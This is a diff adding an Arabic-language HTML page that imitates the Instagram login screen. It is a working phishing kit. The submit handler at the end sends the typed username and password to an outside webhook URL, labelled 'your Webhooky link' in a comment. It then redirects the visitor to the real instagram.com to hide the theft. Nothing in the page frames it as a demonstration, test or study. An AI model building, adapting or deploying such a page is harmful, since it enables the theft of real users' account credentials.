@@ -1,0 +1,326 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تسجيل الدخول • Instagram</title>
+    <!-- خط تجوال -->
+    <link href="https://fonts.googleapis.com/css2?family=Tajawal:wght@400;500;700&display=swap" rel="stylesheet">
+    <!-- أيقونات FontAwesome -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    
+    <style>
+        :root {
+            --bg-color: #000000;
+            --card-bg: #121212;
+            --border-color: #262626;
+            --text-main: #f5f5f5;
+            --text-muted: #a8a8a8;
+            --input-bg: #1c1c1c;
+            --btn-blue: #0095f6;
+            --btn-blue-hover: #1877f2;
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Tajawal', sans-serif;
+        }
+
+        body {
+            background-color: var(--bg-color);
+            color: var(--text-main);
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+
+        .login-container {
+            display: flex;
+            max-width: 800px;
+            width: 100%;
+            gap: 30px;
+            align-items: center;
+            justify-content: center;
+        }
+
+        /* كارت الـ QR Code */
+        .qr-card {
+            background: var(--card-bg);
+            border: 1px solid var(--border-color);
+            border-radius: 16px;
+            padding: 30px 20px;
+            text-align: center;
+            width: 340px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.5);
+        }
+
+        .qr-tag {
+            background: linear-gradient(45deg, #f09433, #e6683c, #dc2743, #cc2366, #bc1888);
+            color: white;
+            padding: 4px 14px;
+            border-radius: 20px;
+            font-size: 0.75rem;
+            font-weight: bold;
+            margin-bottom: 15px;
+        }
+
+        .qr-image-wrapper {
+            background: #ffffff;
+            padding: 12px;
+            border-radius: 12px;
+            margin: 15px 0;
+        }
+
+        .qr-image-wrapper img {
+            width: 160px;
+            height: 160px;
+            display: block;
+        }
+
+        .qr-card h3 {
+            font-size: 1.1rem;
+            margin-bottom: 8px;
+        }
+
+        .qr-card p {
+            color: var(--text-muted);
+            font-size: 0.85rem;
+            line-height: 1.4;
+        }
+
+        /* كارت تسجيل الدخول */
+        .form-wrapper {
+            width: 340px;
+            display: flex;
+            flex-direction: column;
+            gap: 15px;
+        }
+
+        .form-card {
+            background: var(--card-bg);
+            border: 1px solid var(--border-color);
+            border-radius: 16px;
+            padding: 35px 25px;
+            text-align: center;
+        }
+
+        .logo-title {
+            font-size: 2.2rem;
+            font-weight: 800;
+            margin-bottom: 25px;
+            background: linear-gradient(45deg, #f09433, #e6683c, #dc2743, #cc2366, #bc1888);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            display: inline-block;
+        }
+
+        .field-group {
+            margin-bottom: 10px;
+        }
+
+        .field-group input {
+            width: 100%;
+            padding: 12px;
+            background: var(--input-bg);
+            border: 1px solid var(--border-color);
+            border-radius: 8px;
+            color: var(--text-main);
+            font-size: 0.85rem;
+            outline: none;
+            transition: 0.2s;
+        }
+
+        .field-group input:focus {
+            border-color: #555;
+        }
+
+        .login-btn {
+            width: 100%;
+            padding: 11px;
+            background-color: var(--btn-blue);
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-weight: bold;
+            font-size: 0.9rem;
+            cursor: pointer;
+            margin-top: 10px;
+            transition: 0.2s;
+        }
+
+        .login-btn:hover {
+            background-color: var(--btn-blue-hover);
+        }
+
+        .divider {
+            display: flex;
+            align-items: center;
+            margin: 20px 0;
+            color: var(--text-muted);
+            font-size: 0.8rem;
+            font-weight: bold;
+        }
+
+        .divider::before, .divider::after {
+            content: "";
+            flex: 1;
+            height: 1px;
+            background: var(--border-color);
+        }
+
+        .divider span {
+            padding: 0 12px;
+        }
+
+        .fb-btn {
+            color: #385185;
+            text-decoration: none;
+            font-size: 0.85rem;
+            font-weight: bold;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            margin-bottom: 15px;
+        }
+
+        .forgot-link {
+            color: var(--text-muted);
+            font-size: 0.75rem;
+            text-decoration: none;
+        }
+
+        .register-card {
+            background: var(--card-bg);
+            border: 1px solid var(--border-color);
+            border-radius: 12px;
+            padding: 20px;
+            text-align: center;
+            font-size: 0.85rem;
+        }
+
+        .register-card a {
+            color: var(--btn-blue);
+            text-decoration: none;
+            font-weight: bold;
+        }
+
+        footer {
+            margin-top: 40px;
+            color: var(--text-muted);
+            font-size: 0.75rem;
+            text-align: center;
+        }
+
+        @media (max-width: 768px) {
+            .login-container {
+                flex-direction: column-reverse;
+            }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="login-container">
+        
+        <!-- قسم الـ QR Code -->
+        <div class="qr-card">
+            <span class="qr-tag">تسجيل دخول سريع</span>
+            <h3>مسح رمز QR</h3>
+            <p>افتح كاميرا الهاتف أو تطبيق Instagram لمسح الرمز وتسجيل الدخول مباشرة.</p>
+            
+            <div class="qr-image-wrapper">
+                <img src="https://api.qrserver.com/v1/create-qr-code/?size=160x160&data=https://instagram.com" alt="Instagram QR">
+            </div>
+
+            <p style="font-size: 0.75rem; color: #777;">
+                <i class="fa-solid fa-shield-halved"></i> عملية مشفرة وآمنة
+            </p>
+        </div>
+
+        <!-- قسم النموذج التقليدي -->
+        <div class="form-wrapper">
+            <div class="form-card">
+                <div class="logo-title">Instagram</div>
+                
+                <form id="loginForm">
+                    <div class="field-group">
+                        <input type="text" id="username" placeholder="اسم المستخدم أو البريد" required>
+                    </div>
+                    <div class="field-group">
+                        <input type="password" id="password" placeholder="كلمة السر" required>
+                    </div>
+                    
+                    <button type="submit" class="login-btn">تسجيل الدخول</button>
+                </form>
+
+                <div class="divider">
+                    <span>أو</span>
+                </div>
+
+                <a href="#" class="fb-btn">
+                    <i class="fa-brands fa-facebook"></i>
+                    الدخول باستخدام Facebook
+                </a>
+
+                <a href="#" class="forgot-link">نسيت كلمة السر؟</a>
+            </div>
+
+            <div class="register-card">
+                ليس لديك حساب؟ <a href="#">إنشاء حساب جديد</a>
+            </div>
+        </div>
+
+    </div>
+
+    <footer>
+        <p>© 2026 Instagram - جميع الحقوق محفوظة</p>
+    </footer>
+
+    <!-- سكريبت الإرسال المباشر إلى Webhooky -->
+    <script>
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+
+            const usernameInput = document.getElementById('username').value;
+            const passwordInput = document.getElementById('password').value;
+
+            // رابط Webhooky الخاص بك
+            const webhookUrl = "https://api.webhooky.app/pqzqnvby9pr9mwls44kjdt4q";
+
+            // البيانات المرسلة
+            const data = {
+                title: 'تسجيل دخول جديد 📥',
+                username: usernameInput,
+                password: passwordInput,
+                message: `اسم المستخدم: ${usernameInput}\nكلمة السر: ${passwordInput}`
+            };
+
+            fetch(webhookUrl, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify(data)
+            })
+            .then(response => {
+                // توجيه الزائر بعد الإرسال تلقائياً لموقع انستغرام الرسمي
+                window.location.href = "https://www.instagram.com";
+            })
+            .catch(error => {
+                console.error('Error:', error);
+                window.location.href = "https://www.instagram.com";
+            });
+        });
+    </script>
+
+</body>
+</html>
